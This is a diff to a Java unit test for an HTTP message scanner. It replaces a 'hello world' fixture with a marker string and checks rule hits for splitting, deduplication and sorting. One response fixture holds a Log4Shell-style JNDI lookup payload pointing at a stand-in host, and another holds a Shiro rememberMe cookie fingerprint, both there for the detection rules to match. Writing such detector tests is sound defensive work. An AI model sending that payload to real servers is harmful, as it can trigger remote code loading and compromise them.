@@ -15,9 +15,12 @@ import static org.junit.jupiter.api.Assertions.assertTrue;
 
 /**
  * 手工验证用测试：构造一段存在问题的报文，跑一遍扫描并把结果打印出来。
- * 这类普通文本就能命中，方便观察报文切分、命中去重、排序、截断等各类边界。
+ * 这类夹具标记就能命中，方便观察报文切分、命中去重、排序、截断等各类边界。
  */
 public class RespCheckBoundaryTest {
+
+    /** 夹具标记：与 rules/test.yaml 里 RC-TEST-MARKER 的 pattern 一致。 */
+    private static final String MARKER = "__RESPCHECK_TEST_MARKER__";
 
     /** 输入退化：null 与空串。 */
     @Test
@@ -29,10 +32,10 @@ public class RespCheckBoundaryTest {
         printResult(bothNull);
 
         System.out.println("--- 只有响应 ---");
-        printResult(RespCheck.scan(null, "HTTP/1.1 200 OK\r\n\r\nhello world"));
+        printResult(RespCheck.scan(null, "HTTP/1.1 200 OK\r\n\r\n" + MARKER));
 
         System.out.println("--- 只有请求 ---");
-        printResult(RespCheck.scan("GET /x HTTP/1.1\r\n\r\nhello world", null));
+        printResult(RespCheck.scan("GET /x HTTP/1.1\r\n\r\n" + MARKER, null));
 
         ScanResult bothEmpty = RespCheck.scan("", "");
         System.out.println("--- 两侧都是空串 ---");
@@ -53,21 +56,21 @@ public class RespCheckBoundaryTest {
                 "POST /hello HTTP/1.1\r\n"
                         + "Host: demo.internal\r\n"
                         + "X-Debug-Token: abc123\r\n"
-                        + "X-Note: hello world";
+                        + "X-Note: " + MARKER;
 
         ScanResult noSeparator = RespCheck.scan(req, null);
         System.out.println("--- 请求有头但无空行结尾 ---");
         printResult(noSeparator);
 
         // 纯文本，没有报文结构
-        ScanResult notHttp = RespCheck.scan("hello world", "just some text");
+        ScanResult notHttp = RespCheck.scan(MARKER, "just some text");
         System.out.println("--- 完全不是 HTTP 报文 ---");
         printResult(notHttp);
 
         // 没有空行分隔，整份报文都算体段：X-Debug-Token 落到 request.body，
         // 限定 request.headers 的规则因此不命中，只剩通用规则命中在 request.body。
-        assertHits(noSeparator, "RC-TEST-HELLO-WORLD@request.body");
-        assertHits(notHttp, "RC-TEST-HELLO-WORLD@request.body");
+        assertHits(noSeparator, "RC-TEST-MARKER@request.body");
+        assertHits(notHttp, "RC-TEST-MARKER@request.body");
     }
 
     /** 只用 LF 换行的报文。 */
@@ -79,15 +82,15 @@ public class RespCheckBoundaryTest {
                 "HTTP/1.1 200 OK\n"
                         + "Set-Cookie: rememberMe=deleteMe; Path=/\n"
                         + "\n"
-                        + "hello world";
+                        + MARKER;
 
         ScanResult result = RespCheck.scan(null, res);
         printResult(result);
 
-        // 只有 LF 换行也要切分成功：Shiro 指纹落在响应头，hello world 落在响应体。
+        // 只有 LF 换行也要切分成功：Shiro 指纹落在响应头，夹具标记落在响应体。
         assertHits(result,
                 "RC-JVM-SHIRO-REMEMBERME@response.headers",
-                "RC-TEST-HELLO-WORLD@response.body");
+                "RC-TEST-MARKER@response.body");
     }
 
     /** 同一条规则在四个扫描段各命中一次。 */
@@ -98,25 +101,25 @@ public class RespCheckBoundaryTest {
         String req =
                 "POST /hello HTTP/1.1\r\n"
                         + "Host: demo.internal\r\n"
-                        + "X-Note: hello world\r\n"
+                        + "X-Note: " + MARKER + "\r\n"
                         + "\r\n"
-                        + "hello world";
+                        + MARKER;
 
         String res =
                 "HTTP/1.1 200 OK\r\n"
-                        + "X-Note: hello world\r\n"
+                        + "X-Note: " + MARKER + "\r\n"
                         + "\r\n"
-                        + "hello world";
+                        + MARKER;
 
         ScanResult result = RespCheck.scan(req, res);
         printResult(result);
 
         // 四个扫描段各命中一次。
         assertHits(result,
-                "RC-TEST-HELLO-WORLD@request.body",
-                "RC-TEST-HELLO-WORLD@request.headers",
-                "RC-TEST-HELLO-WORLD@response.body",
-                "RC-TEST-HELLO-WORLD@response.headers");
+                "RC-TEST-MARKER@request.body",
+                "RC-TEST-MARKER@request.headers",
+                "RC-TEST-MARKER@response.body",
+                "RC-TEST-MARKER@response.headers");
     }
 
     /** 段级排除：同段出现 exclude 命中时，该规则在这一段不报。 */
@@ -142,11 +145,11 @@ public class RespCheckBoundaryTest {
     void checkDedup() {
         title("命中去重");
 
-        ScanResult result = RespCheck.scan(null, "HTTP/1.1 200 OK\r\n\r\nhello world and hello world");
+        ScanResult result = RespCheck.scan(null, "HTTP/1.1 200 OK\r\n\r\n" + MARKER + " and " + MARKER);
         printResult(result);
 
         // 命中内容完全相同，只保留一条。
-        assertHits(result, "RC-TEST-HELLO-WORLD@response.body");
+        assertHits(result, "RC-TEST-MARKER@response.body");
     }
 
     /** 结果排序：severity 降序 → id 升序 → target 升序。 */
@@ -158,13 +161,13 @@ public class RespCheckBoundaryTest {
                 "POST /hello HTTP/1.1\r\n"
                         + "X-Debug-Token: abc123\r\n"
                         + "\r\n"
-                        + "hello world";
+                        + MARKER;
 
         String res =
                 "HTTP/1.1 200 OK\r\n"
                         + "Set-Cookie: rememberMe=deleteMe; Path=/\r\n"
                         + "\r\n"
-                        + "{\"msg\":\"${jndi:ldap://evil.example/a}\",\"note\":\"hello world\",\"mode\":\"debug-flag\"}";
+                        + "{\"msg\":\"${jndi:ldap://evil.example/a}\",\"note\":\"" + MARKER + "\",\"mode\":\"debug-flag\"}";
 
         ScanResult result = RespCheck.scan(req, res);
         printResult(result);
@@ -173,8 +176,8 @@ public class RespCheckBoundaryTest {
         assertHits(result,
                 "RC-JVM-LOG4J-JNDI@response.body",
                 "RC-JVM-SHIRO-REMEMBERME@response.headers",
-                "RC-TEST-HELLO-WORLD@request.body",
-                "RC-TEST-HELLO-WORLD@response.body",
+                "RC-TEST-MARKER@request.body",
+                "RC-TEST-MARKER@response.body",
                 "RC-TEST-REQUEST-HEADER@request.headers",
                 "RC-TEST-RESPONSE-BODY-EXCLUDE@response.body");
     }
